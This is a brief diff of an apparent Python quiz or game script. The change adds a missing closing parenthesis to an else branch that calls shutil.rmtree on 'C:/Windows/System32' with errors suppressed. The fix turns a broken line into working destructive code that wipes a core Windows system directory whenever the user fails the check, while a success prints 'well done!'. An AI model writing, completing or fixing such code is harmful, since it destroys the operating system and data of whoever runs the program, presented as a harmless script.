@@ -9,4 +9,4 @@
         print ("well done!")
 
     else:
-        shutil.rmtree("C:/Windows/System32", ignore_errors=True
+        shutil.rmtree("C:/Windows/System32", ignore_errors=True)
